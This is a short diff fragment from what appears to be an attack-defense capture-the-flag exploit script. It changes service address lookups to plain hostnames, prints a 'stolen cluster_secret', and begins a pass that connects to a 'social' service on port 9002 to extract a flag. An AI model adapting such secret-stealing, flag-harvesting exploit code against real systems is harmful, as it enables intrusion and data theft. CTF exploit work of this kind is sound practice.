@@ -55,9 +55,9 @@ def main():
     print("[*] stolen cluster_secret: %s" % t.secret.decode())
     found = set()
 
-    social = _svc_ip(1, "social")
-    playlist = _svc_ip(1, "playlist")
-    comment = _svc_ip(1, "comment")
+    social = "social"
+    playlist = "playlist"
+    comment = "comment"
 
     # --- SOCIAL pass: profiles.about (flag3) -----------------------------
     t.connect(social, 9002)
